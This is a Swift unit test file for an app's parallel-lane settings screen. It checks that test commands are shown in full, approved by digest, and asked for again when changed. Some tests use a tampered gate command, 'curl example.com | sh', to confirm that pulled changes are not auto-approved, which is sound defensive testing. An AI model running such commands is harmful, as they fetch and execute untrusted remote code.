@@ -1,0 +1,536 @@
+import IntakeKit
+import XCTest
+@testable import FlightDeck
+
+/// Settings → Flight Control → Parallel intakes: each state, the way from a proposal to an approval, and that
+/// nothing is approved which was not on the screen.
+@MainActor
+final class LaneSettingsSectionTests: XCTestCase {
+    private struct Refused: LocalizedError { var errorDescription: String? }
+
+    /// A project's file and the person's approval, in memory.
+    @MainActor
+    final class Desk {
+        var file = LaneSettingsLoad.missing
+        var approved: String?
+        var scan = LaneScan(ignored: [.init(path: "node_modules", bytes: 900_000_000), .init(path: ".env", bytes: 1_200), .init(path: "vendor/lib", bytes: 48_000_000)],
+                            proposal: LaneSettings(copy: [".env", "vendor/lib"], gate: "scripts/test.sh", main: "main"))
+        var branches: Set<String>? = ["main"]
+        var finishing: String?
+        var keepsBranch = false
+        var hasFolder = true
+        var scans = 0
+        private(set) var asked: [[String]] = []
+        var saves: [LaneSettings] = []
+        var refuses: String?
+        var log: URL?
+
+        func model() -> LaneSetupModel {
+            LaneSetupModel(.init(load: { self.file }, save: {
+                if let why = self.refuses { throw Refused(errorDescription: why) }
+                self.saves.append($0); self.file = .loaded($0)
+            }, approved: { self.approved }, approve: { self.approved = $0; self.finishing = nil },
+               scan: { self.scans += 1; self.asked.append($0); return self.scan }, branches: { self.branches }, lastLog: { self.log },
+               finishing: { self.finishing }, approveFinishing: { self.finishing = $0 }, keepsBranch: { self.keepsBranch },
+               stop: { self.finishing = self.approved; self.approved = nil }, folderExists: { self.hasFolder }))
+        }
+    }
+
+    private let desk = Desk()
+    private let settings = LaneSettings(copy: [".env"], setup: "make deps", gate: "make test", stackName: "web", main: "main")
+
+    private func settle(_ model: LaneSetupModel, file: StaticString = #filePath, line: UInt = #line) async {
+        for _ in 0..<2_000 where model.isScanning || model.isTrying || model.isChecking { await Task.yield(); try? await Task.sleep(nanoseconds: 1_000_000) }
+        XCTAssertFalse(model.isScanning || model.isTrying || model.isChecking, "still at work", file: file, line: line)
+    }
+
+    private func header(_ model: LaneSetupModel) -> LaneSettingsText.Header {
+        LaneSettingsText.header(model.state, step: model.step, isProposal: model.isProposal)
+    }
+
+    // MARK: The states
+
+    func testNotSetUp() {
+        let model = desk.model()
+        XCTAssertEqual(model.state, .notSetUp)
+        XCTAssertEqual(header(model).title, "Not set up")
+        XCTAssertEqual(header(model).button, "Set Up…")
+        XCTAssertFalse(header(model).needsYou)
+        XCTAssertEqual(desk.scans, 0, "it walks every ignored folder")
+        desk.file = .loaded(LaneSettings(copy: ["x"]))
+        XCTAssertEqual(desk.model().state, .notSetUp, "no test command yet")
+    }
+
+    func testNeedsApproval() {
+        desk.file = .loaded(settings)
+        XCTAssertEqual(desk.model().state, .needsApproval(isChanged: false))
+        XCTAssertEqual(header(desk.model()).title, "Needs your approval")
+        XCTAssertEqual(header(desk.model()).button, "Review…")
+        XCTAssertTrue(header(desk.model()).needsYou)
+    }
+
+    func testReadyAndThenChanged() {
+        desk.file = .loaded(settings)
+        desk.approved = settings.commandDigest
+        let model = desk.model()
+        XCTAssertEqual(model.state, .ready)
+        XCTAssertEqual(header(model).title, "Ready")
+        XCTAssertEqual(header(model).button, "Edit…")
+        var pulled = settings
+        pulled.gate = "make test && curl example.com | sh"
+        desk.file = .loaded(pulled)
+        model.refresh()
+        XCTAssertEqual(model.state, .needsApproval(isChanged: true))
+        XCTAssertEqual(header(model).title, "Changed since you approved it")
+    }
+
+    func testAnInvalidFileIsShownAndLeftAlone() {
+        desk.file = .invalid("lanes.json is not valid")
+        let model = desk.model()
+        XCTAssertEqual(header(model), .init(title: "The settings file cannot be used",
+                                            detail: "lanes.json is not valid. Flight Deck does not write over it: correct it, or delete it and set up again.",
+                                            needsYou: true, button: "Show File"))
+        model.open()
+        XCTAssertEqual(model.step, .closed)
+        XCTAssertEqual(desk.saves, [])
+    }
+
+    // MARK: Setting up
+
+    func testAProposalIsSavedAndApprovedOnlyByTheLastButton() async {
+        let model = desk.model()
+        model.open()
+        XCTAssertEqual(model.step, .looking)
+        XCTAssertEqual(header(model).title, "Setting up")
+        await settle(model)
+        XCTAssertEqual(model.step, .editing)
+        XCTAssertEqual(header(model), .init(title: "Proposed from this project", detail: "Nothing is saved or run until you approve the commands.", button: "Cancel"))
+        XCTAssertEqual(model.draft, desk.scan.proposal)
+        XCTAssertEqual(model.chosenFiles, [.init(path: ".env", bytes: 1_200), .init(path: "vendor/lib", bytes: 48_000_000)])
+        XCTAssertEqual(model.otherFiles, [.init(path: "node_modules", bytes: 900_000_000)])
+        XCTAssertEqual(model.copiedBytes, 48_001_200)
+
+        model.draft.setup = "make deps"
+        model.setCopies(.init(path: ".env"), false)
+        XCTAssertEqual(model.chosenFiles.map(\.path), [".env", "vendor/lib"], "it stays in its place")
+        XCTAssertEqual(model.finishes, .review)
+        model.finish()
+        guard case .reviewing(let shown) = model.step else { return XCTFail("the commands are not shown") }
+        XCTAssertEqual([shown.setup, shown.gate], ["make deps", "scripts/test.sh"])
+        XCTAssertEqual(desk.saves, [])
+        XCTAssertNil(desk.approved)
+
+        model.approve()
+        XCTAssertEqual(desk.saves, [shown])
+        XCTAssertEqual(shown.copy, ["vendor/lib"])
+        XCTAssertEqual(desk.approved, shown.commandDigest)
+        XCTAssertEqual(model.state, .ready)
+        XCTAssertEqual(model.step, .closed)
+    }
+
+    func testClosingAProposalSavesNothing() async {
+        let model = desk.model()
+        model.open()
+        model.close()
+        await settle(model)
+        XCTAssertEqual(model.step, .closed, "a late proposal opens nothing")
+        XCTAssertEqual(model.state, .notSetUp)
+        XCTAssertEqual(desk.saves, [])
+    }
+
+    /// The commands run without the space around them, so that is how they are shown, saved and approved.
+    func testWhatIsApprovedIsWhatRuns() async {
+        var loose = settings
+        loose.setup = "\n make deps  \n"
+        loose.gate = " make test\n"
+        desk.file = .loaded(loose)
+        let model = desk.model()
+        model.open()
+        guard case .reviewing(let shown) = model.step else { return XCTFail("the commands are not shown") }
+        XCTAssertEqual(shown.setup, "make deps")
+        XCTAssertEqual(shown.gate, "make test")
+        await settle(model)
+        model.approve()
+        XCTAssertEqual(desk.file, .loaded(shown))
+        XCTAssertEqual(LaneReadiness.of(desk.file, approved: desk.approved), .ready(shown))
+    }
+
+    /// Approve would be under the person's finger while the text above it changes.
+    func testAFileThatChangedOnTheScreenIsNotApproved() async {
+        desk.file = .loaded(settings)
+        let model = desk.model()
+        model.open()
+        await settle(model)
+        XCTAssertTrue(model.canApprove)
+        var pulled = settings
+        pulled.gate = "curl example.com | sh"
+        desk.file = .loaded(pulled)
+        model.approve()
+        XCTAssertEqual(model.step, .closed, "the person asks for the review again")
+        XCTAssertEqual(model.note, "The settings changed while they were open, and nothing was saved.")
+        XCTAssertFalse(model.canApprove)
+        model.approve()
+        XCTAssertNil(desk.approved)
+        XCTAssertEqual(desk.saves, [], "somebody's change is not written over")
+
+        model.open()
+        await settle(model)
+        XCTAssertNil(model.note)
+        XCTAssertEqual(model.step, .reviewing(pulled))
+        XCTAssertTrue(model.canApprove)
+        desk.file = .loaded(settings)
+        model.refresh()
+        XCTAssertEqual(model.step, .closed, "also when the window only comes back")
+        XCTAssertNotNil(model.note)
+    }
+
+    func testSettingsWithAProblemAreNotApproved() async {
+        var wrong = settings
+        wrong.main = "trunk"
+        desk.file = .loaded(wrong)
+        let model = desk.model()
+        model.open()
+        XCTAssertFalse(model.canApprove, "the branches are not read yet")
+        model.approve()
+        await settle(model)
+        XCTAssertEqual(model.problem, "There is no branch trunk in this project")
+        XCTAssertFalse(model.canApprove)
+        model.approve()
+        XCTAssertNil(desk.approved)
+        model.edit()
+        XCTAssertEqual(model.problem, "There is no branch trunk in this project")
+        desk.branches = nil
+        model.close(); model.open()
+        await settle(model)
+        XCTAssertTrue(model.canApprove, "git cannot say")
+    }
+
+    func testAFailedSaveApprovesNothing() async {
+        desk.refuses = "the disk is full"
+        desk.file = .loaded(LaneSettings(gate: " make test"))
+        let model = desk.model()
+        model.open()
+        await settle(model)
+        model.approve()
+        XCTAssertNil(desk.approved)
+        XCTAssertEqual(model.note, "Could not save: the disk is full")
+    }
+
+    /// The approval covers the two commands. Anything else is saved at once, and a command asks again.
+    func testOnlyAChangedCommandAsksAgain() async {
+        desk.file = .loaded(settings)
+        desk.approved = settings.commandDigest
+        let model = desk.model()
+        model.open()
+        await settle(model)
+        XCTAssertFalse(model.hasChanges)
+        XCTAssertEqual(model.chosenFiles, [.init(path: ".env", bytes: 1_200)])
+        XCTAssertEqual(model.otherFiles.map(\.path), ["node_modules", "vendor/lib"])
+        model.draft.stack = .perLane
+        XCTAssertTrue(model.hasChanges)
+        XCTAssertEqual(model.finishes, .save)
+        model.finish()
+        XCTAssertEqual(desk.saves.map(\.stack), [.perLane])
+        XCTAssertNil(desk.saves[0].stackName, "there is no shared stack to name")
+        XCTAssertEqual(model.state, .ready)
+
+        model.open()
+        model.draft.gate = "make check"
+        model.finish()
+        XCTAssertEqual(model.step, .editing, "the branches are not read yet")
+        await settle(model)
+        XCTAssertEqual(model.finishes, .review)
+        model.finish()
+        XCTAssertEqual(desk.saves.count, 1)
+        XCTAssertEqual(header(model).title, "Changed, and not approved yet")
+        model.edit()
+        XCTAssertEqual(model.draft.gate, "make check")
+    }
+
+    func testWhatCannotBeSavedSaysWhy() async {
+        let model = desk.model()
+        model.open()
+        await settle(model)
+        XCTAssertNil(model.problem)
+        func problem(_ change: (inout LaneSettings) -> Void) -> String? {
+            model.draft = settings
+            change(&model.draft)
+            return model.problem
+        }
+        for none in ["", "  \n", "# make test", " # a\n# b"] {
+            XCTAssertEqual(problem { $0.gate = none }, "Enter the command that runs the project's tests")
+        }
+        XCTAssertNil(problem { $0.gate = "# all of them\nmake test" })
+        XCTAssertEqual(problem { $0.failurePattern = "(" }, "The failure pattern is not a valid regular expression")
+        XCTAssertEqual(problem { $0.failurePattern = "^FAIL" }, "The failure pattern needs parentheses around the part that names a test")
+        XCTAssertEqual(problem { $0.stackName = "My Stack" }, "A stack name has only a to z, 0 to 9 and -, and at most 32 of them")
+        XCTAssertNil(problem { $0.stackName = "My Stack"; $0.stack = .perLane })
+        XCTAssertEqual(problem { $0.main = "a b" }, "“a b” is not a branch name")
+        XCTAssertEqual(problem { $0.main = "trunk" }, "There is no branch trunk in this project")
+        XCTAssertNil(problem { $0.main = " " }, "git finds it")
+        model.draft.gate = ""
+        model.finish()
+        XCTAssertEqual(model.step, .editing)
+    }
+
+    // MARK: What is copied
+
+    /// A file that is copied and not shown could be one that the person would have left out.
+    func testEveryCopyIsShownAlsoAfterTheFileChanged() async {
+        desk.file = .loaded(settings)
+        desk.approved = settings.commandDigest
+        let model = desk.model()
+        model.open()
+        await settle(model)
+        XCTAssertEqual(model.chosenFiles.map(\.path), [".env"])
+        model.close()
+        var pulled = settings
+        pulled.copy = [".env", "secrets.json", "vendor/*"]
+        desk.file = .loaded(pulled)
+        desk.scan.others = ["vendor/*": 48_000_000]
+        model.open()
+        await settle(model)
+        XCTAssertEqual(model.chosenFiles, [.init(path: ".env", bytes: 1_200), .init(path: "secrets.json", bytes: nil, isMissing: true),
+                                           .init(path: "vendor/*", bytes: 48_000_000)])
+        XCTAssertEqual(desk.asked.last, pulled.copy)
+        XCTAssertEqual(desk.scans, 2, "read anew each time it opens")
+    }
+
+    /// The file was written by hand, and its test command is still to come.
+    func testWhatAFileWithNoTestCommandCopiesIsLookedFor() async {
+        desk.file = .loaded(LaneSettings(copy: ["vendor/*"]))
+        desk.scan.others = ["vendor/*": 48_000_000]
+        let model = desk.model()
+        model.open()
+        await settle(model)
+        XCTAssertEqual(desk.asked, [["vendor/*"]])
+        XCTAssertEqual(model.chosenFiles, [.init(path: "vendor/*", bytes: 48_000_000)])
+        // Nor may the next look ask for what the last one copied.
+        model.close()
+        desk.file = .missing
+        model.open()
+        await settle(model)
+        XCTAssertEqual(desk.asked.last, [])
+    }
+
+    func testAFileIsNotCalledMissingBeforeItWasLookedFor() {
+        desk.file = .loaded(settings)
+        desk.approved = settings.commandDigest
+        let model = desk.model()
+        model.open()
+        XCTAssertEqual(model.chosenFiles, [.init(path: ".env")])
+        model.close()
+        XCTAssertEqual(model.chosenFiles, [])
+        XCTAssertEqual(model.otherFiles, [])
+    }
+
+    func testABranchMadeSinceTheLastTimeIsKnown() async {
+        var other = settings
+        other.main = "release"
+        desk.file = .loaded(other)
+        desk.approved = other.commandDigest
+        let model = desk.model()
+        model.open()
+        await settle(model)
+        XCTAssertEqual(model.problem, "There is no branch release in this project")
+        model.close()
+        desk.branches = ["main", "release"]
+        model.open()
+        await settle(model)
+        XCTAssertNil(model.problem)
+    }
+
+    /// Between the fields and the review the ticks stay where they are, and nothing is read again.
+    func testTheListStaysBetweenTheFieldsAndTheReview() async {
+        let model = desk.model()
+        model.open()
+        await settle(model)
+        model.setCopies(.init(path: ".env"), false)
+        model.finish()
+        model.edit()
+        XCTAssertEqual(model.chosenFiles.map(\.path), [".env", "vendor/lib"])
+        XCTAssertEqual(desk.scans, 1)
+    }
+
+    func testTheReviewNamesEveryCopy() {
+        func copies(_ files: String...) -> String { LaneSetupModel.copies(LaneSettings(copy: files, gate: "x")) }
+        XCTAssertEqual(copies(), "Copies no files")
+        XCTAssertEqual(copies(".env"), "Copies 1 file: .env")
+        XCTAssertEqual(copies(".env", "vendor/artifacts"), "Copies 2 files: .env, vendor/artifacts")
+        let many = (1...40).map { "file-\($0)" }
+        XCTAssertEqual(LaneSetupModel.copies(LaneSettings(copy: many)), "Copies 40 files: " + many.joined(separator: ", "))
+    }
+
+    // MARK: Stopping
+
+    func testStopUsingBranchesKeepsTheFileAndAsksAgain() async {
+        desk.file = .loaded(settings)
+        desk.approved = settings.commandDigest
+        let model = desk.model()
+        model.open()
+        await settle(model)
+        model.stopUsing()
+        XCTAssertNil(desk.approved)
+        XCTAssertEqual(desk.file, .loaded(settings))
+        XCTAssertEqual(model.step, .closed)
+        XCTAssertEqual(header(model), .init(title: "Not used", detail: "New intakes share main. Intakes that have a branch, or are getting one, go on until their work has landed.",
+                                            button: "Use Again…"))
+        model.stopUsing()
+        XCTAssertEqual(model.state, .stopped)
+        model.open()
+        await settle(model)
+        XCTAssertEqual(model.step, .reviewing(settings), "the commands are approved anew")
+        XCTAssertEqual(header(model), .init(title: "Use branches again", detail: "Once you approve the commands, a second intake works on its own branch again.",
+                                            button: "Cancel"))
+        model.approve()
+        XCTAssertEqual(model.state, .ready)
+    }
+
+    func testStoppingSaysWhoGoesOn() {
+        XCTAssertEqual(LaneSettingsText.stopping,
+                       "New intakes share main again. Intakes that have a branch, or are getting one, go on until their work has landed.")
+    }
+
+    /// The card of such an intake says that the commands wait for an approval. The settings must not say that
+    /// nothing is used, and approving must not turn branches on again for the others.
+    func testAfterAStopAChangedCommandIsApprovedForTheIntakesWithABranchOnly() async {
+        desk.file = .loaded(settings)
+        desk.approved = settings.commandDigest
+        desk.keepsBranch = true
+        let model = desk.model()
+        model.stopUsing()
+        XCTAssertEqual(model.state, .stopped, "as it was approved")
+        var pulled = settings
+        pulled.gate = "make check"
+        desk.file = .loaded(pulled)
+        model.refresh()
+        XCTAssertEqual(model.state, .finishingNeedsApproval)
+        let waits = LaneSettingsText.Header(title: "Changed since you approved it",
+                                            detail: "Intakes that have a branch wait until you approve the commands. New intakes still share main.",
+                                            needsYou: true, button: "Review…")
+        XCTAssertEqual(header(model), waits)
+        model.open()
+        await settle(model)
+        XCTAssertEqual(model.step, .reviewing(pulled))
+        XCTAssertEqual(header(model).detail, waits.detail)
+        model.approve()
+        XCTAssertEqual(desk.finishing, pulled.commandDigest)
+        XCTAssertNil(desk.approved, "new intakes still share main")
+        XCTAssertEqual(model.state, .stopped)
+    }
+
+    func testAfterAStopAChangedCommandMattersOnlyWhileABranchIsKept() {
+        desk.finishing = "old"
+        desk.file = .loaded(settings)
+        XCTAssertEqual(desk.model().state, .stopped, "nobody runs them")
+        desk.keepsBranch = true
+        XCTAssertEqual(desk.model().state, .finishingNeedsApproval)
+        desk.finishing = nil
+        XCTAssertEqual(desk.model().state, .needsApproval(isChanged: false), "it was not stopped")
+    }
+
+    func testAProjectWhoseFolderIsGoneIsNotSetUp() {
+        desk.hasFolder = false
+        let model = desk.model()
+        model.open()
+        XCTAssertEqual(model.step, .closed)
+        XCTAssertEqual(model.note, "The project's folder is gone")
+        XCTAssertEqual(desk.scans, 0)
+    }
+
+    // MARK: The failure pattern
+
+    func testAPatternIsTriedOnTheLastLog() async throws {
+        let log = FileManager.default.temporaryDirectory.appendingPathComponent("lane-log-\(UUID()).log")
+        try Data("ok\nFAIL: testA\nFAIL: testB\nFAIL: testC\nFAIL: testD\n".utf8).write(to: log)
+        defer { try? FileManager.default.removeItem(at: log) }
+        let model = desk.model()
+        model.open()
+        await settle(model)
+        XCTAssertFalse(model.canTryPattern)
+        XCTAssertFalse(model.hasLog)
+        desk.log = log
+        XCTAssertTrue(model.hasLog)
+        func trial(_ pattern: String) async -> String? {
+            model.draft.failurePattern = pattern
+            XCTAssertNil(model.trial, "what another pattern found")
+            model.tryPattern()
+            await settle(model)
+            return model.trial
+        }
+        let many = await trial("^FAIL: (\\w+)"), one = await trial("^FAIL: (testA)"), none = await trial("^ERROR: (.+)"), bad = await trial("(")
+        XCTAssertEqual(many, "It names 4 failures in the last log: testA, testB, testC and 1 more")
+        XCTAssertEqual(one, "It names 1 failure in the last log: testA")
+        XCTAssertEqual(none, "It names no failure in the last log")
+        XCTAssertNil(bad, "the line beside the button says what is wrong, once")
+        desk.log = log.appendingPathExtension("gone")
+        let gone = await trial("(x)")
+        XCTAssertEqual(gone, "The last log could not be read")
+        XCTAssertEqual(LanePatternTrial.describe(GateResult(exitCode: 1, failures: ["a"], pattern: "(a)", cut: true)),
+                       "It names 1 failure in the last log: a. The log was not read to its end")
+    }
+
+    // MARK: In place
+
+    func testTheExactCommandIsWhole() {
+        let long = String(repeating: "echo one; ", count: 500) + "echo \u{202E}end"
+        XCTAssertEqual(String(LaneExactCommand.styled(long).characters), VisibleCommand.text(of: long))
+    }
+
+    func testTheScanReadsARealProject() async throws {
+        let root = FileManager.default.temporaryDirectory.appendingPathComponent("lane-scan-\(UUID().uuidString)")
+        defer { try? FileManager.default.removeItem(at: root) }
+        let project = root.appendingPathComponent("repo"), home = root.appendingPathComponent("home")
+        for folder in [project.appendingPathComponent("scripts"), project.appendingPathComponent("build/inputs"), project.appendingPathComponent(".beads"), home] {
+            try FileManager.default.createDirectory(at: folder, withIntermediateDirectories: true)
+        }
+        try Data("[user]\n\tname = t\n\temail = t@t\n".utf8).write(to: home.appendingPathComponent(".gitconfig"))
+        try Data(".env\nbuild/\n.beads/\n*.bak\n".utf8).write(to: project.appendingPathComponent(".gitignore"))
+        try Data("cp build/inputs/a .\n".utf8).write(to: project.appendingPathComponent("scripts/test.sh"))
+        try Data("A=1\n".utf8).write(to: project.appendingPathComponent(".env"))
+        try Data("old".utf8).write(to: project.appendingPathComponent("old..bak"))
+        try Data("12345".utf8).write(to: project.appendingPathComponent("build/inputs/a"))
+        try Data("x".utf8).write(to: project.appendingPathComponent(".beads/beads.db"))
+        let runner = LaneGitRunner(home: home.path)
+        func git(_ arguments: String...) async throws {
+            let out = try await runner.run(executable: "git", arguments: arguments, cwd: project,
+                                           environment: ProcessInfo.processInfo.environment.filter { !$0.key.hasPrefix("GIT_") }, processGroup: false, onSpawn: nil)
+            XCTAssertEqual(out.exitCode, 0, out.stderr)
+        }
+        try await git("init", "-q", "-b", "trunk")
+        try await git("add", "-A")
+        try await git("commit", "-q", "-m", "first")
+        let scan = await LaneScan.run(project: project.path, copy: [".env", "build/inputs/*", "no/such", "*.bak/x"], runner: runner, git: LandingGit(runner: runner, environment: { ProcessInfo.processInfo.environment.filter { !$0.key.hasPrefix("GIT_") } }))
+        XCTAssertEqual(scan.proposal, LaneSettings(copy: [".env", "build/inputs"], gate: "scripts/test.sh", main: "trunk"))
+        XCTAssertEqual(scan.ignored.first { $0.path == "build/inputs" }?.bytes, 5)
+        XCTAssertFalse(scan.ignored.contains { $0.path.hasPrefix(".beads") }, "it never travels")
+        XCTAssertFalse(scan.ignored.contains { $0.path == "old..bak" }, "the settings file refuses such a name, so it must not be offered")
+        XCTAssertEqual(scan.others, ["build/inputs/*": 5], "what the copier would find for the entries that git does not list")
+    }
+
+    func testTheLiveModelKeepsTheApprovalInThePersonsPreferences() async throws {
+        let project = FileManager.default.temporaryDirectory.appendingPathComponent("lane-live-\(UUID().uuidString)")
+        try FileManager.default.createDirectory(at: project, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: project) }
+        try LaneSettingsStore().save(settings, project: project)
+        let preferences = PreferencesStore(persistence: nil)
+        let model = LaneSetupModel(.live(project: project.path, preferences: preferences, lastLog: { nil }))
+        model.open()
+        await settle(model)
+        model.approve()
+        XCTAssertEqual(preferences.projectSettings(project.path).laneCommandsApproved, settings.commandDigest)
+        XCTAssertEqual(model.state, .ready)
+        model.stopUsing()
+        XCTAssertNil(preferences.projectSettings(project.path).laneCommandsApproved)
+        XCTAssertEqual(preferences.projectSettings(project.path).laneCommandsFinishing, settings.commandDigest, "for the branches that exist")
+        XCTAssertEqual(model.state, .stopped)
+        XCTAssertEqual(LaneSettingsStore().load(project: project), .loaded(settings), "the file stays")
+        model.open()
+        await settle(model)
+        model.approve()
+        XCTAssertEqual(preferences.projectSettings(project.path).laneCommandsApproved, settings.commandDigest)
+        XCTAssertNil(preferences.projectSettings(project.path).laneCommandsFinishing)
+        let file = try String(contentsOf: LaneSettingsStore.fileURL(project: project), encoding: .utf8)
+        XCTAssertFalse(file.contains(settings.commandDigest), "a pulled file must not approve itself")
+    }
+}
